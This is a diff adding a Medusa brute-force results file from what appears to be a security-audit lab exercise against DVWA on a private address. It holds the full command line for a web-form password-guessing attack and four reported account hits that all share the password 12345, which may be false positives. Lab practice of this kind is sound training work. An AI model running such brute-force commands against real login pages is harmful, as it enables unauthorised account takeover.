@@ -1,0 +1,7 @@
+# Medusa v.2.3 (2026-11-27 19:20:15)
+# medusa -h 192.168.56.102 -U /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/user.txt -P /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/pass.txt -M web-form -O /home/lorenzo/auditoria-seguran[C3][A7]a/results/medusa_dvwa.txt  -m PAGE: /dvwa/login.php  -m FORM: username=^USER^&password=^PASS^&Login=Login  -m Fail:Login failed  -t 4 
+2026-11-27 19:20:15 ACCOUNT FOUND: [web-form] Host: 192.168.56.102 User: admin Password: 12345 [SUCCESS]
+2026-11-27 19:20:15 ACCOUNT FOUND: [web-form] Host: 192.168.56.102 User: msfadmin Password: 12345 [SUCCESS]
+2026-11-27 19:20:15 ACCOUNT FOUND: [web-form] Host: 192.168.56.102 User: root Password: 12345 [SUCCESS]
+2026-11-27 19:20:15 ACCOUNT FOUND: [web-form] Host: 192.168.56.102 User: ftp Password: 12345 [SUCCESS]
+# Medusa has finished (2026-11-27 19:20:15).
